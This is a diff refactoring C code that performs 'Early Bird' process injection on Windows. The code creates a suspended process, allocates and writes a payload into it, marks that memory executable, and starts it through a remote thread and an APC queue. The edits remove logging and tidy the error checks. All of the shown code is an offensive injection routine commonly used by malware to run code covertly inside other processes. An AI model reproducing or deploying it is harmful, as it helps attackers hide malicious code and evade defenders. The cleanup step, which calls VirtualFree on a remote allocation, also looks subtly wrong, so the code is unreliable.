@@ -18,9 +18,8 @@ BOOL CreateSuspendedProcess
 
 	if (!CreateProcessW(TargetProcessPath, NULL, NULL, NULL, FALSE, CREATE_SUSPENDED, NULL, NULL, &si, &pi))
 	{
-		WARN("Failed To Create Process: %ls", TargetProcessPath);
 		PRINT_ERROR("CreateProcessW");
-		return FALSE; // no point of continuing if we can't even create the process
+		return FALSE;
 	}
 
 	INFO("[0x%p] Process Handle", pi.hProcess);
@@ -48,41 +47,33 @@ BOOL WritePayloadViaEarlyBirdInjection
 
 	BOOL		State			= TRUE;
 	PVOID		PayloadBuffer	= NULL;
-	DWORD		dwOldProtection = 0;
+	DWORD		OldProtection = 0;
 	SIZE_T		BytesWritten	= 0;
 
-	if (!(PayloadBuffer = VirtualAllocEx(ProcessHandle, NULL, PayloadSize, (MEM_COMMIT | MEM_RESERVE), PAGE_READWRITE)) || PayloadBuffer == NULL)
+	if ((PayloadBuffer = VirtualAllocEx(ProcessHandle, NULL, PayloadSize, (MEM_COMMIT | MEM_RESERVE), PAGE_READWRITE)) == NULL)
 	{
-		WARN("Failed To Allocate %zu Bytes to Payload Buffer!", PayloadSize);
 		PRINT_ERROR("VirtualAllocEx");
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("Successfully Allocated %zu Bytes To Target Process!", PayloadSize);
 	INFO("[0x%p] Payload Buffer", PayloadBuffer);
 
-	if (!WriteProcessMemory(ProcessHandle, PayloadBuffer, Payload, PayloadSize, &BytesWritten) || BytesWritten != PayloadSize)
+	if (!WriteProcessMemory(ProcessHandle, PayloadBuffer, Payload, PayloadSize, &BytesWritten))
 	{
-		WARN("Failed To Write %zu Bytes to Target Process!", PayloadSize);
 		PRINT_ERROR("WriteProcessMemory");
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("Successfully Wrote %zu Bytes to Target Process!", PayloadSize);
 	INFO("Wrote Payload @ --> [0x%p]", Payload);
 
-	if (!VirtualProtectEx(ProcessHandle, PayloadBuffer, PayloadSize, PAGE_EXECUTE_READ, &dwOldProtection))
+	if (!VirtualProtectEx(ProcessHandle, PayloadBuffer, PayloadSize, PAGE_EXECUTE_READ, &OldProtection))
 	{
-		WARN("Failed To Change Memory Protections!");
 		PRINT_ERROR("VirtualProtectEx");
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("Memory Protections Changed! PAGE_READWRITE --> PAGE_EXECUTE_READ");
-
-	if (!(ThreadHandle = CreateRemoteThreadEx(ProcessHandle, NULL, 0, (LPTHREAD_START_ROUTINE)PayloadBuffer, NULL, 0, NULL, &ThreadId)) || ThreadHandle == NULL)
+	if ((ThreadHandle = CreateRemoteThreadEx(ProcessHandle, NULL, 0, (LPTHREAD_START_ROUTINE)PayloadBuffer, NULL, 0, NULL, &ThreadId)) == NULL)
 	{
-		WARN("Failed To Create a new Thread Pointing to Our Payload!");
 		PRINT_ERROR("CreateRemoteThreadEx");
 		State = FALSE; goto _END_FUNC;
 	}
@@ -91,7 +82,6 @@ BOOL WritePayloadViaEarlyBirdInjection
 	
 	if (!QueueUserAPC((PAPCFUNC)PayloadBuffer, ThreadHandle, 0))
 	{
-		WARN("Failed To Queue Asynchronous Procedure Call!");
 		PRINT_ERROR("QueueUserAPC");
 		State = FALSE; goto _END_FUNC;
 	}
@@ -110,9 +100,9 @@ _END_FUNC:
 		CloseHandle(ProcessHandle);
 
 	if (ThreadHandle != NULL)
-		CloseHandle(ThreadHandle)
+		CloseHandle(ThreadHandle);
 
-	if (PayloadBuffer)
+	if (PayloadBuffer != NULL)
 		VirtualFree(PayloadBuffer, 0, MEM_RELEASE);
 
 	return State;
